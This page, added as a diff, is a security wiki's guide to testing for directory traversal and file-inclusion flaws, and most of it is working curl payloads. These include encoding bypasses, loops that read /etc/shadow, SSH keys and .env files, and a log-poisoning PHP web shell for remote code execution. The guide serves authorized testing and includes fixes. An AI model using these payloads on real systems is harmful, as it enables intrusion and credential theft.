@@ -1,0 +1,361 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Performing Directory Traversal Testing | risks.dev</title>
+<meta name="description" content="Test web applications for path traversal and Local/Remote File Inclusion vulnerabilities by manipulating file path parameters, applying encoding and...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/performing-directory-traversal-testing">
+<meta property="og:title" content="Performing Directory Traversal Testing | risks.dev">
+<meta property="og:description" content="Test web applications for path traversal and Local/Remote File Inclusion vulnerabilities by manipulating file path parameters, applying encoding and...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/performing-directory-traversal-testing">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/web-application-security">Web application security</a></nav>
+<h1>Performing Directory Traversal Testing</h1>
+<p class="lead">Test web applications for path traversal and Local/Remote File Inclusion vulnerabilities by manipulating file path parameters, applying encoding and filter-bypass techniques, automating discovery with ffuf and dotdotpwn, and reading high-value files or achieving code execution. Use during authorized penetration tests of file download, view, or include functionality, or when assessing APIs that accept file names or file paths as parameters.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-key-concepts">Key Concepts</a></li><li><a href="#s-tools-systems">Tools &amp; Systems</a></li><li><a href="#s-common-scenarios">Common Scenarios</a></li><li><a href="#s-output-format">Output Format</a></li></ul></details>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>During authorized penetration tests when the application handles file paths in URL parameters or request bodies</li>
+<li>When testing file download, file view, or file include functionality</li>
+<li>For assessing Local File Inclusion (LFI) and Remote File Inclusion (RFI) vulnerabilities</li>
+<li>When evaluating template engines, logging systems, or report generators that reference files</li>
+<li>During security assessments of APIs that accept file names or paths as parameters</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li><strong>Authorization</strong>: Written penetration testing agreement for the target</li>
+<li><strong>Burp Suite Professional</strong>: For intercepting and modifying file path parameters</li>
+<li><strong>ffuf</strong>: For fuzzing file path parameters with traversal payloads</li>
+<li><strong>dotdotpwn</strong>: Automated directory traversal fuzzer (<code>apt install dotdotpwn</code>)</li>
+<li><strong>SecLists</strong>: Traversal payload wordlists from Daniel Miessler&#39;s collection</li>
+<li><strong>curl</strong>: For manual testing of traversal payloads</li>
+</ul>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-identify-file-path-parameters">Step 1: Identify File Path Parameters</h3>
+<p>Find application endpoints that reference files through parameters.</p>
+<pre tabindex="0"><code># Common file-handling patterns to look for:
+# /download?file=report.pdf
+# /view?page=about.html
+# /api/files?path=documents/invoice.pdf
+# /template?name=header.html
+# /include?module=sidebar
+# /image?src=photos/avatar.jpg
+# /export?format=csv&amp;template=default
+
+# In Burp Suite, search proxy history for file-related parameters
+# Filter by parameter names: file, path, page, template, include,
+# module, src, doc, document, folder, dir, name, filename
+
+# Test with a known valid file to establish baseline
+curl -s &quot;https://target.example.com/download?file=report.pdf&quot; -o /dev/null -w &quot;%{http_code} %{size_download}&quot;
+
+# Try referencing a file that shouldn't be accessible
+curl -s &quot;https://target.example.com/download?file=../../../etc/passwd&quot;</code></pre>
+<h3 id="s-step-2-test-basic-directory-traversal-payloads">Step 2: Test Basic Directory Traversal Payloads</h3>
+<p>Attempt to escape the intended directory and read sensitive files.</p>
+<pre tabindex="0"><code># Linux traversal payloads
+PAYLOADS=(
+  &quot;../../../etc/passwd&quot;
+  &quot;../../../../etc/passwd&quot;
+  &quot;../../../../../etc/passwd&quot;
+  &quot;../../../../../../etc/passwd&quot;
+  &quot;../../../../../../../etc/passwd&quot;
+  &quot;..%2f..%2f..%2fetc%2fpasswd&quot;
+  &quot;..%252f..%252f..%252fetc%252fpasswd&quot;
+  &quot;%2e%2e/%2e%2e/%2e%2e/etc/passwd&quot;
+  &quot;....//....//....//etc/passwd&quot;
+  &quot;..;/..;/..;/etc/passwd&quot;
+)
+
+for payload in &quot;${PAYLOADS[@]}&quot;; do
+  echo -n &quot;Testing: $payload -&gt; &quot;
+  response=$(curl -s &quot;https://target.example.com/download?file=$payload&quot;)
+  if echo &quot;$response&quot; | grep -q &quot;root:&quot;; then
+    echo &quot;VULNERABLE&quot;
+  else
+    echo &quot;Blocked&quot;
+  fi
+done
+
+# Windows traversal payloads
+WIN_PAYLOADS=(
+  &quot;..\..\..\windows\win.ini&quot;
+  &quot;..%5c..%5c..%5cwindows%5cwin.ini&quot;
+  &quot;..\/..\/..\/windows/win.ini&quot;
+  &quot;....\\....\\....\\windows\\win.ini&quot;
+)
+
+for payload in &quot;${WIN_PAYLOADS[@]}&quot;; do
+  echo -n &quot;Testing: $payload -&gt; &quot;
+  curl -s &quot;https://target.example.com/download?file=$payload&quot; | head -c 100
+  echo
+done</code></pre>
+<h3 id="s-step-3-apply-encoding-and-filter-bypass-techniques">Step 3: Apply Encoding and Filter Bypass Techniques</h3>
+<p>Use various encoding schemes to bypass input validation filters.</p>
+<pre tabindex="0"><code># URL encoding bypass
+curl -s &quot;https://target.example.com/download?file=%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd&quot;
+
+# Double URL encoding
+curl -s &quot;https://target.example.com/download?file=%252e%252e%252f%252e%252e%252f%252e%252e%252fetc%252fpasswd&quot;
+
+# UTF-8 encoding
+curl -s &quot;https://target.example.com/download?file=..%c0%af..%c0%af..%c0%afetc%c0%afpasswd&quot;
+
+# Null byte injection (PHP &lt; 5.3.4)
+curl -s &quot;https://target.example.com/download?file=../../../etc/passwd%00.pdf&quot;
+
+# Path truncation (Windows)
+# Exceeding MAX_PATH (260 chars) to bypass extension checks
+LONG_PATH=&quot;../../../etc/passwd&quot;
+for i in $(seq 1 200); do LONG_PATH=&quot;${LONG_PATH}/.&quot;; done
+curl -s &quot;https://target.example.com/download?file=$LONG_PATH&quot;
+
+# Case manipulation (Windows)
+curl -s &quot;https://target.example.com/download?file=..\..\..\..\WiNdOwS\win.ini&quot;
+
+# Dot-dot-slash variations
+curl -s &quot;https://target.example.com/download?file=....//....//....//etc/passwd&quot;
+curl -s &quot;https://target.example.com/download?file=....//../../../etc/passwd&quot;
+
+# Using absolute path (if filter only blocks relative traversal)
+curl -s &quot;https://target.example.com/download?file=/etc/passwd&quot;</code></pre>
+<h3 id="s-step-4-automate-with-ffuf-and-dotdotpwn">Step 4: Automate with ffuf and dotdotpwn</h3>
+<p>Use automated tools for comprehensive traversal testing.</p>
+<pre tabindex="0"><code># ffuf with traversal payload list
+ffuf -u &quot;https://target.example.com/download?file=FUZZ&quot; \
+  -w /usr/share/seclists/Fuzzing/LFI/LFI-Jhaddix.txt \
+  -mc 200 \
+  -fs 0 \
+  -t 20 -rate 50 \
+  -o traversal-results.json -of json
+
+# dotdotpwn for systematic traversal testing
+dotdotpwn -m http-url \
+  -u &quot;https://target.example.com/download?file=TRAVERSAL&quot; \
+  -k &quot;root:&quot; \
+  -o /tmp/dotdotpwn-results.txt \
+  -d 8 -t 200
+
+# Burp Intruder approach:
+# 1. Send request to Intruder
+# 2. Mark the file parameter value as insertion point
+# 3. Load LFI payload list from SecLists
+# 4. Add Grep Match rules for: &quot;root:&quot;, &quot;[extensions]&quot;, &quot;for 16-bit&quot;
+# 5. Start attack and review matches</code></pre>
+<h3 id="s-step-5-test-local-file-inclusion-lfi-for-code-execution">Step 5: Test Local File Inclusion (LFI) for Code Execution</h3>
+<p>If LFI is confirmed, attempt to escalate to remote code execution.</p>
+<pre tabindex="0"><code># PHP LFI to RCE via log poisoning
+# Step 1: Inject PHP code into access log
+curl -s -A &quot;&lt;?php system(\$_GET['cmd']); ?&gt;&quot; \
+  &quot;https://target.example.com/&quot;
+
+# Step 2: Include the log file via LFI
+curl -s &quot;https://target.example.com/page?file=../../../var/log/apache2/access.log&amp;cmd=id&quot;
+
+# PHP wrapper for file read (base64 encode to avoid parsing)
+curl -s &quot;https://target.example.com/page?file=php://filter/convert.base64-encode/resource=config.php&quot;
+
+# PHP wrapper for code execution
+curl -s -X POST \
+  -d &quot;&lt;?php system('id'); ?&gt;&quot; \
+  &quot;https://target.example.com/page?file=php://input&quot;
+
+# PHP data wrapper
+curl -s &quot;https://target.example.com/page?file=data://text/plain;base64,PD9waHAgc3lzdGVtKCdpZCcpOyA/Pg==&quot;
+
+# Include /proc/self/environ (if readable)
+curl -s -A &quot;&lt;?php phpinfo(); ?&gt;&quot; \
+  &quot;https://target.example.com/page?file=../../../proc/self/environ&quot;
+
+# Session file inclusion
+# Write PHP code into session via another parameter
+# Then include: /tmp/sess_&lt;PHPSESSID&gt;</code></pre>
+<h3 id="s-step-6-read-high-value-files">Step 6: Read High-Value Files</h3>
+<p>Target sensitive configuration and credential files.</p>
+<pre tabindex="0"><code># Linux high-value files
+HIGH_VALUE_LINUX=(
+  &quot;/etc/passwd&quot;
+  &quot;/etc/shadow&quot;
+  &quot;/etc/hosts&quot;
+  &quot;/etc/hostname&quot;
+  &quot;/proc/self/environ&quot;
+  &quot;/proc/self/cmdline&quot;
+  &quot;/var/www/html/.env&quot;
+  &quot;/var/www/html/config.php&quot;
+  &quot;/var/www/html/wp-config.php&quot;
+  &quot;/home/user/.ssh/id_rsa&quot;
+  &quot;/home/user/.bash_history&quot;
+  &quot;/root/.bash_history&quot;
+  &quot;/var/log/auth.log&quot;
+)
+
+for file in &quot;${HIGH_VALUE_LINUX[@]}&quot;; do
+  traversal=&quot;../../../../../../..$file&quot;
+  echo -n &quot;$file: &quot;
+  response=$(curl -s &quot;https://target.example.com/download?file=$traversal&quot;)
+  if [ ${#response} -gt 10 ]; then
+    echo &quot;READABLE (${#response} bytes)&quot;
+  else
+    echo &quot;Not accessible&quot;
+  fi
+done
+
+# Windows high-value files
+HIGH_VALUE_WIN=(
+  &quot;C:\\Windows\\win.ini&quot;
+  &quot;C:\\Windows\\System32\\drivers\\etc\\hosts&quot;
+  &quot;C:\\inetpub\\wwwroot\\web.config&quot;
+  &quot;C:\\Users\\Administrator\\.ssh\\id_rsa&quot;
+  &quot;C:\\xampp\\apache\\conf\\httpd.conf&quot;
+  &quot;C:\\xampp\\mysql\\data\\mysql\\user.MYD&quot;
+)</code></pre>
+<h2 id="s-key-concepts">Key Concepts</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Concept</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Directory Traversal</strong></td>
+<td>Using <code>../</code> sequences to navigate to parent directories and access files outside the intended path</td>
+</tr>
+<tr>
+<td><strong>Local File Inclusion (LFI)</strong></td>
+<td>Server-side inclusion of local files, potentially leading to code execution</td>
+</tr>
+<tr>
+<td><strong>Remote File Inclusion (RFI)</strong></td>
+<td>Including files from external URLs (requires <code>allow_url_include=On</code> in PHP)</td>
+</tr>
+<tr>
+<td><strong>Null Byte Injection</strong></td>
+<td>Using <code>%00</code> to truncate file paths, bypassing extension checks in older PHP versions</td>
+</tr>
+<tr>
+<td><strong>PHP Wrappers</strong></td>
+<td>Protocols like <code>php://filter</code>, <code>php://input</code>, <code>data://</code> for reading and executing files</td>
+</tr>
+<tr>
+<td><strong>Log Poisoning</strong></td>
+<td>Injecting code into log files and then including them via LFI for code execution</td>
+</tr>
+<tr>
+<td><strong>Path Canonicalization</strong></td>
+<td>The process of resolving relative paths to absolute paths, which can be exploited</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-tools-systems">Tools &amp; Systems</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Tool</th>
+<th>Purpose</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Burp Suite Professional</strong></td>
+<td>Request interception and Intruder for automated payload testing</td>
+</tr>
+<tr>
+<td><strong>ffuf</strong></td>
+<td>Fast fuzzing with LFI/traversal wordlists</td>
+</tr>
+<tr>
+<td><strong>dotdotpwn</strong></td>
+<td>Dedicated directory traversal fuzzer with multiple traversal patterns</td>
+</tr>
+<tr>
+<td><strong>LFISuite</strong></td>
+<td>Automated LFI exploitation tool with multiple techniques</td>
+</tr>
+<tr>
+<td><strong>SecLists</strong></td>
+<td>Comprehensive wordlists including LFI payloads and traversal patterns</td>
+</tr>
+<tr>
+<td><strong>Kadimus</strong></td>
+<td>LFI scanning and exploitation tool</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-common-scenarios">Common Scenarios</h2>
+<h3 id="s-scenario-1-file-download-traversal">Scenario 1: File Download Traversal</h3>
+<p>A document download endpoint at <code>/download?file=report.pdf</code> does not validate the file parameter. Replacing the value with <code>../../../etc/passwd</code> returns the server&#39;s password file.</p>
+<h3 id="s-scenario-2-template-lfi-to-rce">Scenario 2: Template LFI to RCE</h3>
+<p>A PHP application includes templates via <code>?page=home</code>. By poisoning the Apache access log with PHP code in the User-Agent header, then including the log file, the attacker achieves remote code execution.</p>
+<h3 id="s-scenario-3-image-path-traversal">Scenario 3: Image Path Traversal</h3>
+<p>An image resizing service accepts <code>?src=images/photo.jpg</code>. The application strips <code>../</code> once but does not recurse, so <code>....//....//etc/passwd</code> bypasses the filter.</p>
+<h3 id="s-scenario-4-windows-iis-configuration-leak">Scenario 4: Windows IIS Configuration Leak</h3>
+<p>A .NET application serves files via <code>?path=docs\manual.pdf</code>. Traversing to <code>..\..\web.config</code> exposes the IIS configuration file containing database connection strings.</p>
+<h2 id="s-output-format">Output Format</h2>
+<pre tabindex="0"><code>## Directory Traversal Finding
+
+**Vulnerability**: Path Traversal / Local File Inclusion
+**Severity**: High (CVSS 8.6)
+**Location**: GET /download?file=../../../etc/passwd
+**OWASP Category**: A01:2021 - Broken Access Control
+
+### Reproduction Steps
+1. Navigate to https://target.example.com/download?file=report.pdf
+2. Replace file parameter: ?file=../../../etc/passwd
+3. Server returns contents of /etc/passwd
+
+### Files Retrieved
+| File | Impact |
+|------|--------|
+| /etc/passwd | User enumeration (42 accounts) |
+| /var/www/html/.env | Database credentials exposed |
+| /home/deploy/.ssh/id_rsa | SSH private key recovered |
+| /proc/self/environ | Environment variables with API keys |
+
+### Filter Bypass Required
+Original `../` stripped by filter. Successful bypass: `....//....//....//etc/passwd`
+
+### Recommendation
+1. Use an allowlist of permitted file names rather than accepting arbitrary paths
+2. Resolve the canonical path and verify it stays within the intended directory
+3. Run the web server with minimal file system permissions
+4. Remove sensitive files from web-accessible directories
+5. Disable PHP wrappers (allow_url_include, allow_url_fopen) if not required</code></pre>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/web-application-security">Web application security</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>performing-directory-traversal-testing</code></li>
+<li>MITRE ATT&amp;CK: T1190, T1059.007, T1505.003, T1083</li>
+<li>NIST CSF: PR.PS-01, ID.RA-01, PR.DS-10, DE.CM-01</li>
+<li>Tools: <a href="/wiki/security-tools#t-burp-suite-professional">Burp Suite Professional</a>, <a href="/wiki/security-tools#t-ffuf">ffuf</a>, <a href="/wiki/security-tools#t-dotdotpwn">dotdotpwn</a>, <a href="/wiki/security-tools#t-lfisuite">LFISuite</a>, <a href="/wiki/security-tools#t-seclists">SecLists</a>, <a href="/wiki/security-tools#t-kadimus">Kadimus</a></li>
+<li><a href="/skills/performing-directory-traversal-testing/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/analyzing-web-server-logs-for-intrusion">Analyzing Web Server Logs for Intrusion</a></li><li><a href="/wiki/guides/exploiting-http-request-smuggling">Exploiting HTTP Request Smuggling</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-idor-vulnerabilities">Exploiting IDOR Vulnerabilities</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-insecure-deserialization">Exploiting Insecure Deserialization</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-server-side-request-forgery">Exploiting Server-Side Request Forgery</a> <span class="badge">Authorized testing</span></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
